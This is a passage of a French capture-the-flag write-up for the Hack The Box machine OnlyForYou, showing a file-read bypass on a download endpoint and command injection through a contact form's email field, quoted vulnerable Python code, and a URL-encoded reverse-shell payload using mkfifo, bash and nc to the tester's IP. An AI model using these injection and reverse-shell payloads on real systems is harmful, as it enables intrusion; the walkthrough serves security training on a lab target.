+</span></span><span class="line"><span class="cl"><span class="nf">Megapixels</span>                      : 0.546
+</span></span><span class="line"><span class="cl"><span class="nf">[x6r3g@e14</span> ~]$ file x6r3g.jpg
+</span></span><span class="line"><span class="cl"><span class="nf">x6r3g.jpg:</span> JPEG image data, JFIF standard 1.01, aspect ratio, density 1x1, segment length 16, baseline, precision 8, 973x561, components 3
+</span></span><span class="line"><span class="cl"><span class="nf">exegol-htb</span> Downloads <span class="c1"># exiftool x6r3g.jpg</span>
+</span></span><span class="line"><span class="cl"><span class="nf">ExifTool</span> Version Number         : 12.16
+</span></span><span class="line"><span class="cl"><span class="nf">File</span> Name                       : x6r3g.jpg
+</span></span><span class="line"><span class="cl"><span class="nf">Directory</span>                       : .
+</span></span><span class="line"><span class="cl"><span class="nf">File</span> Size                       : 18 KiB
+</span></span><span class="line"><span class="cl"><span class="nf">File</span> Modification Date/Time     : 2023:08:11 20:39:04+02:00
+</span></span><span class="line"><span class="cl"><span class="nf">File</span> Access Date/Time           : 2023:08:11 20:39:04+02:00
+</span></span><span class="line"><span class="cl"><span class="nf">File</span> Inode Change Date/Time     : 2023:08:11 20:39:04+02:00
+</span></span><span class="line"><span class="cl"><span class="nf">File</span> Permissions                : rw-rw----
+</span></span><span class="line"><span class="cl"><span class="nf">File</span> Type                       : JPEG
+</span></span><span class="line"><span class="cl"><span class="nf">File</span> Type Extension             : jpg
+</span></span><span class="line"><span class="cl"><span class="nf">MIME</span> Type                       : image/jpeg
+</span></span><span class="line"><span class="cl"><span class="nf">JFIF</span> Version                    : 1.01
+</span></span><span class="line"><span class="cl"><span class="nf">Resolution</span> Unit                 : None
+</span></span><span class="line"><span class="cl"><span class="nf">X</span> Resolution                    : 1
+</span></span><span class="line"><span class="cl"><span class="nf">Y</span> Resolution                    : 1
+</span></span><span class="line"><span class="cl"><span class="nf">Image</span> Width                     : 973
+</span></span><span class="line"><span class="cl"><span class="nf">Image</span> Height                    : 561
+</span></span><span class="line"><span class="cl"><span class="nf">Encoding</span> Process                : Baseline DCT, Huffman coding
+</span></span><span class="line"><span class="cl"><span class="nf">Bits</span> Per Sample                 : 8
+</span></span><span class="line"><span class="cl"><span class="nf">Color</span> Components                : 3
+</span></span><span class="line"><span class="cl"><span class="nf">Y</span> Cb Cr Sub Sampling            : YCbCr4:2:0 <span class="o">(</span><span class="nf">2</span> 2<span class="o">)</span>
+</span></span><span class="line"><span class="cl"><span class="nf">Image</span> Size                      : 973x561
+</span></span><span class="line"><span class="cl"><span class="nf">Megapixels</span>                      : 0.546
+</span></span></code></pre></div><p>Rien d&rsquo;interressant sur le composant qui agit sur l&rsquo;image.</p>
+<h4 id="list">/list<a class="pil" href="#list" aria-label="Lien vers cette section">§</a></h4><p>permet de lister les différentes résolution dispo 100x100 à 700X700
+click bouton redirige avec un POST sur /download</p>
+<h4 id="download">/download<a class="pil" href="#download" aria-label="Lien vers cette section">§</a></h4><p>si le fichier existe devrait télécharger mais rien ne se passe</p>
+<p>Le point de terminaison accepte la méthode POST avec comme paramètre  <code>image=YYYxZZZ.png</code></p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-http" data-lang="http"><span class="line"><span class="cl"><span class="nf">POST</span> <span class="nn">/download</span> <span class="kr">HTTP</span><span class="o">/</span><span class="m">1.1</span>
+</span></span><span class="line"><span class="cl"><span class="n">Host</span><span class="o">:</span> <span class="l">beta.only4you.htb</span>
+</span></span><span class="line"><span class="cl"><span class="n">Content-Length</span><span class="o">:</span> <span class="l">17</span>
+</span></span><span class="line"><span class="cl"><span class="n">Content-Type</span><span class="o">:</span> <span class="l">application/x-www-form-urlencoded</span>
+</span></span><span class="line"><span class="cl"><span class="n">Referer</span><span class="o">:</span> <span class="l">http://beta.only4you.htb/list</span>
+</span></span><span class="line"><span class="cl"><span class="n">Accept-Encoding</span><span class="o">:</span> <span class="l">gzip, deflate</span>
+</span></span><span class="line"><span class="cl"><span class="n">Cookie</span><span class="o">:</span> <span class="l">session=eyJfZmxhc2hlcyI6W3siIHQiOlsiZGFuZ2VyIiwiSW1hZ2UgZG9lc24ndCBleGlzdCEiXX1dfQ.ZNaFKA.HVFAgLyRguVRAarNlIKub_UjbYA</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">image=200x200.png</span></span></code></pre></div><p>Peut-être une sqli ou lfi sur ce param, à voir.</p>
+<h4 id="source">/source<a class="pil" href="#source" aria-label="Lien vers cette section">§</a></h4><p>permet de télécharger un zip avec les sources du projet.</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-shell" data-lang="shell"><span class="line"><span class="cl"><span class="gp">$ </span><span class="nf">unzip</span> source.zip <span class="o">&amp;&amp;</span> <span class="nf">tree</span> beta
+</span></span><span class="line"><span class="cl"><span class="nf">beta</span>
+</span></span><span class="line"><span class="cl"><span class="nf">├──</span> app.py
+</span></span><span class="line"><span class="cl"><span class="nf">├──</span> static
+</span></span><span class="line"><span class="cl"><span class="nf">│  </span> └── img
+</span></span><span class="line"><span class="cl"><span class="nf">│  </span>     └── image-resize.svg
+</span></span><span class="line"><span class="cl"><span class="nf">├──</span> templates
+</span></span><span class="line"><span class="cl"><span class="nf">│  </span> ├── 400.html
+</span></span><span class="line"><span class="cl"><span class="nf">│  </span> ├── 404.html
+</span></span><span class="line"><span class="cl"><span class="nf">│  </span> ├── 405.html
+</span></span><span class="line"><span class="cl"><span class="nf">│  </span> ├── 500.html
+</span></span><span class="line"><span class="cl"><span class="nf">│  </span> ├── convert.html
+</span></span><span class="line"><span class="cl"><span class="nf">│  </span> ├── index.html
+</span></span><span class="line"><span class="cl"><span class="nf">│  </span> ├── list.html
+</span></span><span class="line"><span class="cl"><span class="nf">│  </span> └── resize.html
+</span></span><span class="line"><span class="cl"><span class="nf">├──</span> tool.py
+</span></span><span class="line"><span class="cl"><span class="nf">└──</span> uploads
+</span></span><span class="line"><span class="cl">    <span class="nf">├──</span> convert
+</span></span><span class="line"><span class="cl">    <span class="nf">├──</span> list
+</span></span><span class="line"><span class="cl">    <span class="nf">└──</span> resize
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="nf">7</span> directories, 11 files
+</span></span></code></pre></div><h2 id="lfir">LFI/R<a class="pil" href="#lfir" aria-label="Lien vers cette section">§</a></h2><p>L&rsquo;analyse du code va nous amener sur sune LFI permettant de lire les fichiers sur le serveur.</p>
+<h3 id="beta--analyse-du-code">beta : analyse du code<a class="pil" href="#beta--analyse-du-code" aria-label="Lien vers cette section">§</a></h3><p>il y a un check sur le début du param</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-python" data-lang="python"><span class="line"><span class="cl"><span class="o">...</span>
+</span></span><span class="line"><span class="cl"><span class="nd">@app.route</span><span class="p">(</span><span class="s1">&#39;/download&#39;</span><span class="p">,</span> <span class="n">methods</span><span class="o">=</span><span class="p">[</span><span class="s1">&#39;POST&#39;</span><span class="p">])</span>
+</span></span><span class="line"><span class="cl"><span class="k">def</span> <span class="nf">download</span><span class="p">():</span>
+</span></span><span class="line"><span class="cl">    <span class="n">image</span> <span class="o">=</span> <span class="n">request</span><span class="o">.</span><span class="n">form</span><span class="p">[</span><span class="s1">&#39;image&#39;</span><span class="p">]</span>
+</span></span><span class="line"><span class="cl">    <span class="n">filename</span> <span class="o">=</span> <span class="n">posixpath</span><span class="o">.</span><span class="n">normpath</span><span class="p">(</span><span class="n">image</span><span class="p">)</span> 
+</span></span><span class="line"><span class="cl">    <span class="k">if</span> <span class="s1">&#39;..&#39;</span> <span class="ow">in</span> <span class="n">filename</span> <span class="ow">or</span> <span class="n">filename</span><span class="o">.</span><span class="n">startswith</span><span class="p">(</span><span class="s1">&#39;../&#39;</span><span class="p">):</span>
+</span></span><span class="line"><span class="cl">        <span class="n">flash</span><span class="p">(</span><span class="s1">&#39;Hacking detected!&#39;</span><span class="p">,</span> <span class="s1">&#39;danger&#39;</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">        <span class="k">return</span> <span class="n">redirect</span><span class="p">(</span><span class="s1">&#39;/list&#39;</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl"><span class="o">...</span></span></span></code></pre></div><p>Je teste différents bypass, chgt encodage, double encodage,&hellip; finalement juste <code>/etc/passwd</code> et ça passe&hellip;</p>
+<p>lfr</p>
+<figure class="photo" id="fig-4">
+<a class="zoom-in" href="#zoom-4" aria-label="Agrandir l’image"><img src="/img/HTB-OnlyForYou-1_hu_9e4806f2549b35e9.webp" alt="" width="1290" height="833" loading="lazy" decoding="async"></a>
+</figure>
+<div class="zoom photo" id="zoom-4" role="dialog" aria-label="">
+<a class="zoom-close" href="#fig-4"><span>[fermer]</span></a>
+<img src="/img/HTB-OnlyForYou-1.png" alt="" loading="lazy" decoding="async">
+<a class="zoom-orig" href="/img/HTB-OnlyForYou-1.png">Ouvrir le fichier original</a>
+</div><p>Donc on va avoir un utilisateur <code>john</code>, du mysql et du neo4j.</p>
+<p>exploration</p>
+<figure class="photo" id="fig-5">
+<a class="zoom-in" href="#zoom-5" aria-label="Agrandir l’image"><img src="/img/HTB-OnlyForYou-2_hu_e88af1ee21e5dc5.webp" alt="" width="1179" height="592" loading="lazy" decoding="async"></a>
+</figure>
+<div class="zoom photo" id="zoom-5" role="dialog" aria-label="">
+<a class="zoom-close" href="#fig-5"><span>[fermer]</span></a>
+<img src="/img/HTB-OnlyForYou-2.png" alt="" loading="lazy" decoding="async">
+<a class="zoom-orig" href="/img/HTB-OnlyForYou-2.png">Ouvrir le fichier original</a>
+</div><figure class="photo" id="fig-6">
+<a class="zoom-in" href="#zoom-6" aria-label="Agrandir l’image"><img src="/img/HTB-OnlyForYou-3_hu_b1bff1517b382810.webp" alt="" width="1204" height="654" loading="lazy" decoding="async"></a>
+</figure>
+<div class="zoom photo" id="zoom-6" role="dialog" aria-label="">
+<a class="zoom-close" href="#fig-6"><span>[fermer]</span></a>
+<img src="/img/HTB-OnlyForYou-3.png" alt="" loading="lazy" decoding="async">
+<a class="zoom-orig" href="/img/HTB-OnlyForYou-3.png">Ouvrir le fichier original</a>
+</div><figure class="photo" id="fig-7">
+<a class="zoom-in" href="#zoom-7" aria-label="Agrandir l’image"><img src="/img/HTB-OnlyForYou-4_hu_3a73246e077b71fa.webp" alt="" width="1202" height="576" loading="lazy" decoding="async"></a>
+</figure>
+<div class="zoom photo" id="zoom-7" role="dialog" aria-label="">
+<a class="zoom-close" href="#fig-7"><span>[fermer]</span></a>
+<img src="/img/HTB-OnlyForYou-4.png" alt="" loading="lazy" decoding="async">
+<a class="zoom-orig" href="/img/HTB-OnlyForYou-4.png">Ouvrir le fichier original</a>
+</div><p>La LFI ne nous donne rien de plus sur l&rsquo;application <code>beta</code> , on a déjà accès aux sources d&rsquo;ailleurs.</p>
+<h2 id="rce">RCE<a class="pil" href="#rce" aria-label="Lien vers cette section">§</a></h2><p>Le site principal respecte la même structure avec un <code>app.py</code> à la racine et fait référence à <code>form.py</code> concernant la partie formulaire de contact et envoi de mail.</p>
+<figure class="photo" id="fig-8">
+<a class="zoom-in" href="#zoom-8" aria-label="Agrandir l’image"><img src="/img/HTB-OnlyForYou-5_hu_28af71ec76db76d9.webp" alt="" width="1255" height="808" loading="lazy" decoding="async"></a>
+</figure>
+<div class="zoom photo" id="zoom-8" role="dialog" aria-label="">
+<a class="zoom-close" href="#fig-8"><span>[fermer]</span></a>
+<img src="/img/HTB-OnlyForYou-5.png" alt="" loading="lazy" decoding="async">
+<a class="zoom-orig" href="/img/HTB-OnlyForYou-5.png">Ouvrir le fichier original</a>
+</div><p><code>form.py</code></p>
+<figure class="photo" id="fig-9">
+<a class="zoom-in" href="#zoom-9" aria-label="Agrandir l’image"><img src="/img/HTB-OnlyForYou-6_hu_d0ae300d7840c122.webp" alt="" width="1252" height="512" loading="lazy" decoding="async"></a>
+</figure>
+<div class="zoom photo" id="zoom-9" role="dialog" aria-label="">
+<a class="zoom-close" href="#fig-9"><span>[fermer]</span></a>
+<img src="/img/HTB-OnlyForYou-6.png" alt="" loading="lazy" decoding="async">
+<a class="zoom-orig" href="/img/HTB-OnlyForYou-6.png">Ouvrir le fichier original</a>
+</div><div class="highlight"><pre tabindex="0" class="chroma"><code class="language-python" data-lang="python"><span class="line"><span class="cl"><span class="kn">import</span> <span class="nn">smtplib</span><span class="o">,</span> <span class="nn">re</span>
+</span></span><span class="line"><span class="cl"><span class="kn">from</span> <span class="nn">email.message</span> <span class="kn">import</span> <span class="n">EmailMessage</span>
+</span></span><span class="line"><span class="cl"><span class="kn">from</span> <span class="nn">subprocess</span> <span class="kn">import</span> <span class="n">PIPE</span><span class="p">,</span> <span class="n">run</span>
+</span></span><span class="line"><span class="cl"><span class="kn">import</span> <span class="nn">ipaddress</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="k">def</span> <span class="nf">issecure</span><span class="p">(</span><span class="n">email</span><span class="p">,</span> <span class="n">ip</span><span class="p">):</span>
+</span></span><span class="line"><span class="cl">	<span class="k">if</span> <span class="ow">not</span> <span class="n">re</span><span class="o">.</span><span class="k">match</span><span class="p">(</span><span class="s2">&#34;([A-Za-z0-9]+[.-_])*[A-Za-z0-9]+@[A-Za-z0-9-]+(\.[A-Z|a-z]{2,})&#34;</span><span class="p">,</span> <span class="n">email</span><span class="p">):</span>
+</span></span><span class="line"><span class="cl">		<span class="k">return</span> <span class="mi">0</span>
+</span></span><span class="line"><span class="cl">	<span class="k">else</span><span class="p">:</span>
+</span></span><span class="line"><span class="cl">		<span class="n">domain</span> <span class="o">=</span> <span class="n">email</span><span class="o">.</span><span class="n">split</span><span class="p">(</span><span class="s2">&#34;@&#34;</span><span class="p">,</span> <span class="mi">1</span><span class="p">)[</span><span class="mi">1</span><span class="p">]</span>
+</span></span><span class="line"><span class="cl">		<span class="n">result</span> <span class="o">=</span> <span class="n">run</span><span class="p">([</span><span class="sa">f</span><span class="s2">&#34;dig txt </span><span class="si">{</span><span class="n">domain</span><span class="si">}</span><span class="s2">&#34;</span><span class="p">],</span> <span class="n">shell</span><span class="o">=</span><span class="kc">True</span><span class="p">,</span> <span class="n">stdout</span><span class="o">=</span><span class="n">PIPE</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">		<span class="n">output</span> <span class="o">=</span> <span class="n">result</span><span class="o">.</span><span class="n">stdout</span><span class="o">.</span><span class="n">decode</span><span class="p">(</span><span class="s1">&#39;utf-8&#39;</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">		<span class="k">if</span> <span class="s2">&#34;v=spf1&#34;</span> <span class="ow">not</span> <span class="ow">in</span> <span class="n">output</span><span class="p">:</span>
+</span></span><span class="line"><span class="cl">			<span class="k">return</span> <span class="mi">1</span>
+</span></span><span class="line"><span class="cl">		<span class="k">else</span><span class="p">:</span>
+</span></span><span class="line"><span class="cl">			<span class="n">domains</span> <span class="o">=</span> <span class="p">[]</span>
+</span></span><span class="line"><span class="cl">			<span class="n">ips</span> <span class="o">=</span> <span class="p">[]</span>
+</span></span><span class="line"><span class="cl">			<span class="k">if</span> <span class="s2">&#34;include:&#34;</span> <span class="ow">in</span> <span class="n">output</span><span class="p">:</span>
+</span></span><span class="line"><span class="cl">				<span class="n">dms</span> <span class="o">=</span> <span class="s1">&#39;&#39;</span><span class="o">.</span><span class="n">join</span><span class="p">(</span><span class="n">re</span><span class="o">.</span><span class="n">findall</span><span class="p">(</span><span class="sa">r</span><span class="s2">&#34;include:.*\.[A-Z|a-z]{2,}&#34;</span><span class="p">,</span> <span class="n">output</span><span class="p">))</span><span class="o">.</span><span class="n">split</span><span class="p">(</span><span class="s2">&#34;include:&#34;</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">				<span class="n">dms</span><span class="o">.</span><span class="n">pop</span><span class="p">(</span><span class="mi">0</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">				<span class="k">for</span> <span class="n">domain</span> <span class="ow">in</span> <span class="n">dms</span><span class="p">:</span>
+</span></span><span class="line"><span class="cl">					<span class="n">domains</span><span class="o">.</span><span class="n">append</span><span class="p">(</span><span class="n">domain</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">				<span class="k">while</span> <span class="kc">True</span><span class="p">:</span>
+</span></span><span class="line"><span class="cl">					<span class="k">for</span> <span class="n">domain</span> <span class="ow">in</span> <span class="n">domains</span><span class="p">:</span>
+</span></span><span class="line"><span class="cl">						<span class="n">result</span> <span class="o">=</span> <span class="n">run</span><span class="p">([</span><span class="sa">f</span><span class="s2">&#34;dig txt </span><span class="si">{</span><span class="n">domain</span><span class="si">}</span><span class="s2">&#34;</span><span class="p">],</span> <span class="n">shell</span><span class="o">=</span><span class="kc">True</span><span class="p">,</span> <span class="n">stdout</span><span class="o">=</span><span class="n">PIPE</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">						<span class="n">output</span> <span class="o">=</span> <span class="n">result</span><span class="o">.</span><span class="n">stdout</span><span class="o">.</span><span class="n">decode</span><span class="p">(</span><span class="s1">&#39;utf-8&#39;</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">						<span class="k">if</span> <span class="s2">&#34;include:&#34;</span> <span class="ow">in</span> <span class="n">output</span><span class="p">:</span>
+</span></span><span class="line"><span class="cl">							<span class="n">dms</span> <span class="o">=</span> <span class="s1">&#39;&#39;</span><span class="o">.</span><span class="n">join</span><span class="p">(</span><span class="n">re</span><span class="o">.</span><span class="n">findall</span><span class="p">(</span><span class="sa">r</span><span class="s2">&#34;include:.*\.[A-Z|a-z]{2,}&#34;</span><span class="p">,</span> <span class="n">output</span><span class="p">))</span><span class="o">.</span><span class="n">split</span><span class="p">(</span><span class="s2">&#34;include:&#34;</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">							<span class="n">domains</span><span class="o">.</span><span class="n">clear</span><span class="p">()</span>
+</span></span><span class="line"><span class="cl">							<span class="k">for</span> <span class="n">domain</span> <span class="ow">in</span> <span class="n">dms</span><span class="p">:</span>
+</span></span><span class="line"><span class="cl">								<span class="n">domains</span><span class="o">.</span><span class="n">append</span><span class="p">(</span><span class="n">domain</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">						<span class="k">elif</span> <span class="s2">&#34;ip4:&#34;</span> <span class="ow">in</span> <span class="n">output</span><span class="p">:</span>
+</span></span><span class="line"><span class="cl">							<span class="n">ipaddresses</span> <span class="o">=</span> <span class="s1">&#39;&#39;</span><span class="o">.</span><span class="n">join</span><span class="p">(</span><span class="n">re</span><span class="o">.</span><span class="n">findall</span><span class="p">(</span><span class="sa">r</span><span class="s2">&#34;ip4:+[0-9]+\.[0-9]+\.[0-9]+\.[0-9]+[/]?[0-9]</span><span class="si">{2}</span><span class="s2">&#34;</span><span class="p">,</span> <span class="n">output</span><span class="p">))</span><span class="o">.</span><span class="n">split</span><span class="p">(</span><span class="s2">&#34;ip4:&#34;</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">							<span class="n">ipaddresses</span><span class="o">.</span><span class="n">pop</span><span class="p">(</span><span class="mi">0</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">							<span class="k">for</span> <span class="n">i</span> <span class="ow">in</span> <span class="n">ipaddresses</span><span class="p">:</span>
+</span></span><span class="line"><span class="cl">								<span class="n">ips</span><span class="o">.</span><span class="n">append</span><span class="p">(</span><span class="n">i</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">						<span class="k">else</span><span class="p">:</span>
+</span></span><span class="line"><span class="cl">							<span class="k">pass</span>
+</span></span><span class="line"><span class="cl">					<span class="k">break</span>
+</span></span><span class="line"><span class="cl">			<span class="k">elif</span> <span class="s2">&#34;ip4&#34;</span> <span class="ow">in</span> <span class="n">output</span><span class="p">:</span>
+</span></span><span class="line"><span class="cl">				<span class="n">ipaddresses</span> <span class="o">=</span> <span class="s1">&#39;&#39;</span><span class="o">.</span><span class="n">join</span><span class="p">(</span><span class="n">re</span><span class="o">.</span><span class="n">findall</span><span class="p">(</span><span class="sa">r</span><span class="s2">&#34;ip4:+[0-9]+\.[0-9]+\.[0-9]+\.[0-9]+[/]?[0-9]</span><span class="si">{2}</span><span class="s2">&#34;</span><span class="p">,</span> <span class="n">output</span><span class="p">))</span><span class="o">.</span><span class="n">split</span><span class="p">(</span><span class="s2">&#34;ip4:&#34;</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">				<span class="n">ipaddresses</span><span class="o">.</span><span class="n">pop</span><span class="p">(</span><span class="mi">0</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">				<span class="k">for</span> <span class="n">i</span> <span class="ow">in</span> <span class="n">ipaddresses</span><span class="p">:</span>
+</span></span><span class="line"><span class="cl">					<span class="n">ips</span><span class="o">.</span><span class="n">append</span><span class="p">(</span><span class="n">i</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">			<span class="k">else</span><span class="p">:</span>
+</span></span><span class="line"><span class="cl">				<span class="k">return</span> <span class="mi">1</span>
+</span></span><span class="line"><span class="cl">		<span class="k">for</span> <span class="n">i</span> <span class="ow">in</span> <span class="n">ips</span><span class="p">:</span>
+</span></span><span class="line"><span class="cl">			<span class="k">if</span> <span class="n">ip</span> <span class="o">==</span> <span class="n">i</span><span class="p">:</span>
+</span></span><span class="line"><span class="cl">				<span class="k">return</span> <span class="mi">2</span>
+</span></span><span class="line"><span class="cl">			<span class="k">elif</span> <span class="n">ipaddress</span><span class="o">.</span><span class="n">ip_address</span><span class="p">(</span><span class="n">ip</span><span class="p">)</span> <span class="ow">in</span> <span class="n">ipaddress</span><span class="o">.</span><span class="n">ip_network</span><span class="p">(</span><span class="n">i</span><span class="p">):</span>
+</span></span><span class="line"><span class="cl">				<span class="k">return</span> <span class="mi">2</span>
+</span></span><span class="line"><span class="cl">			<span class="k">else</span><span class="p">:</span>
+</span></span><span class="line"><span class="cl">				<span class="k">return</span> <span class="mi">1</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="k">def</span> <span class="nf">sendmessage</span><span class="p">(</span><span class="n">email</span><span class="p">,</span> <span class="n">subject</span><span class="p">,</span> <span class="n">message</span><span class="p">,</span> <span class="n">ip</span><span class="p">):</span>
+</span></span><span class="line"><span class="cl">	<span class="n">status</span> <span class="o">=</span> <span class="n">issecure</span><span class="p">(</span><span class="n">email</span><span class="p">,</span> <span class="n">ip</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">	<span class="k">if</span> <span class="n">status</span> <span class="o">==</span> <span class="mi">2</span><span class="p">:</span>
+</span></span><span class="line"><span class="cl">		<span class="n">msg</span> <span class="o">=</span> <span class="n">EmailMessage</span><span class="p">()</span>
+</span></span><span class="line"><span class="cl">		<span class="n">msg</span><span class="p">[</span><span class="s1">&#39;From&#39;</span><span class="p">]</span> <span class="o">=</span> <span class="sa">f</span><span class="s1">&#39;</span><span class="si">{</span><span class="n">email</span><span class="si">}</span><span class="s1">&#39;</span>
+</span></span><span class="line"><span class="cl">		<span class="n">msg</span><span class="p">[</span><span class="s1">&#39;To&#39;</span><span class="p">]</span> <span class="o">=</span> <span class="s1">&#39;info@only4you.htb&#39;</span>
+</span></span><span class="line"><span class="cl">		<span class="n">msg</span><span class="p">[</span><span class="s1">&#39;Subject&#39;</span><span class="p">]</span> <span class="o">=</span> <span class="sa">f</span><span class="s1">&#39;</span><span class="si">{</span><span class="n">subject</span><span class="si">}</span><span class="s1">&#39;</span>
+</span></span><span class="line"><span class="cl">		<span class="n">msg</span><span class="p">[</span><span class="s1">&#39;Message&#39;</span><span class="p">]</span> <span class="o">=</span> <span class="sa">f</span><span class="s1">&#39;</span><span class="si">{</span><span class="n">message</span><span class="si">}</span><span class="s1">&#39;</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">		<span class="n">smtp</span> <span class="o">=</span> <span class="n">smtplib</span><span class="o">.</span><span class="n">SMTP</span><span class="p">(</span><span class="n">host</span><span class="o">=</span><span class="s1">&#39;localhost&#39;</span><span class="p">,</span> <span class="n">port</span><span class="o">=</span><span class="mi">25</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">		<span class="n">smtp</span><span class="o">.</span><span class="n">send_message</span><span class="p">(</span><span class="n">msg</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">		<span class="n">smtp</span><span class="o">.</span><span class="n">quit</span><span class="p">()</span>
+</span></span><span class="line"><span class="cl">		<span class="k">return</span> <span class="n">status</span>
+</span></span><span class="line"><span class="cl">	<span class="k">elif</span> <span class="n">status</span> <span class="o">==</span> <span class="mi">1</span><span class="p">:</span>
+</span></span><span class="line"><span class="cl">		<span class="k">return</span> <span class="n">status</span>
+</span></span><span class="line"><span class="cl">	<span class="k">else</span><span class="p">:</span>
+</span></span><span class="line"><span class="cl">		<span class="k">return</span> <span class="n">status</span></span></span></code></pre></div><p>je creuse la piste de la commande <code>dig</code></p>
+<p>test du formulaire</p>
+<figure class="photo" id="fig-10">
+<a class="zoom-in" href="#zoom-10" aria-label="Agrandir l’image"><img src="/img/HTB-OnlyForYou-7_hu_b6dc4758d6d2ae9c.webp" alt="" width="957" height="465" loading="lazy" decoding="async"></a>
+</figure>
+<div class="zoom photo" id="zoom-10" role="dialog" aria-label="">
+<a class="zoom-close" href="#fig-10"><span>[fermer]</span></a>
+<img src="/img/HTB-OnlyForYou-7.png" alt="" loading="lazy" decoding="async">
+<a class="zoom-orig" href="/img/HTB-OnlyForYou-7.png">Ouvrir le fichier original</a>
+</div><p>la requête sous-jacente</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-http" data-lang="http"><span class="line"><span class="cl"><span class="nf">POST</span> <span class="nn">/</span> <span class="kr">HTTP</span><span class="o">/</span><span class="m">1.1</span>
+</span></span><span class="line"><span class="cl"><span class="n">Host</span><span class="o">:</span> <span class="l">only4you.htb</span>
+</span></span><span class="line"><span class="cl"><span class="n">Content-Type</span><span class="o">:</span> <span class="l">application/x-www-form-urlencoded</span>
+</span></span><span class="line"><span class="cl"><span class="n">User-Agent</span><span class="o">:</span> <span class="l">Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/112.0.5615.50 Safari/537.36</span>
+</span></span><span class="line"><span class="cl"><span class="n">Accept</span><span class="o">:</span> <span class="l">text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">name=x6r3g&amp;email=x6r3g%40example.com&amp;subject=test&amp;message=test</span></span></code></pre></div><p>D&rsquo;après le code ça fait un <code>dig txt</code> sur le domaine, voyons comment l&rsquo;exploiter en ajoutant un pipe suivi d&rsquo;un <code>curl</code> vers ma machine voir si ça arrive.</p>
+<p>Modification de la requête et rejeu</p>
+<figure class="photo" id="fig-11">
+<a class="zoom-in" href="#zoom-11" aria-label="Agrandir l’image"><img src="/img/HTB-OnlyForYou-8_hu_22d0f6beae494bfc.webp" alt="" width="804" height="383" loading="lazy" decoding="async"></a>
+</figure>
+<div class="zoom photo" id="zoom-11" role="dialog" aria-label="">
+<a class="zoom-close" href="#fig-11"><span>[fermer]</span></a>
+<img src="/img/HTB-OnlyForYou-8.png" alt="" loading="lazy" decoding="async">
+<a class="zoom-orig" href="/img/HTB-OnlyForYou-8.png">Ouvrir le fichier original</a>
+</div><p>La requête arrive, on a notre RCE</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-shell" data-lang="shell"><span class="line"><span class="cl"><span class="gp">$ </span><span class="nf">python3</span> <span class="l">-m</span> http.server 80
+</span></span><span class="line"><span class="cl"><span class="nf">Serving</span> HTTP on 0.0.0.0 port 80 <span class="o">(</span><span class="nf">http://0.0.0.0:80/</span><span class="o">)</span> ...
+</span></span><span class="line"><span class="cl"><span class="nf">10.10.11.210</span> - - [12/Aug/2023 20:30:10] <span class="s2">&#34;GET / HTTP/1.1&#34;</span> 200 -
+</span></span></code></pre></div><h2 id="reverse-shell">Reverse shell<a class="pil" href="#reverse-shell" aria-label="Lien vers cette section">§</a></h2><p>Maintenant qu&rsquo;on a une RCE, essayons d&rsquo;obtenir un shell pour aller plus loin,</p>
+<p>Toujours relou l&rsquo;encodage d&rsquo;un revshell via http&hellip;remplacer &ldquo;espace&rdquo; par &ldquo;+&rdquo;,  &ldquo;;&rdquo; par &ldquo;%3b&rdquo;,  une &ldquo;&amp;&rdquo; par &ldquo;%26&rdquo;, etc&hellip;</p>
+<blockquote>
+<p>Dans Burp, il y a un raccourci pour ça :  <code>&lt;ctrl+u&gt;</code> pour encoder la selection active.</p>
+
+</blockquote><div class="highlight"><pre tabindex="0" class="chroma"><code class="language-http" data-lang="http"><span class="line"><span class="cl"><span class="nf">POST</span> <span class="nn">/</span> <span class="kr">HTTP</span><span class="o">/</span><span class="m">1.1</span>
+</span></span><span class="line"><span class="cl"><span class="n">Host</span><span class="o">:</span> <span class="l">only4you.htb</span>
+</span></span><span class="line"><span class="cl"><span class="n">Origin</span><span class="o">:</span> <span class="l">http://only4you.htb</span>
+</span></span><span class="line"><span class="cl"><span class="n">Content-Type</span><span class="o">:</span> <span class="l">application/x-www-form-urlencoded</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">name=x6r3g&amp;email=x6r3g%40example.com|rm+/tmp/f%3bmkfifo+/tmp/f%3bcat+/tmp/f|bash+-i+2&gt;%261|nc+10.10.16.69+4444+&gt;/tmp/f&amp;subject=test&amp;message=test</span></span></code></pre></div><p>Commande CURL</p>
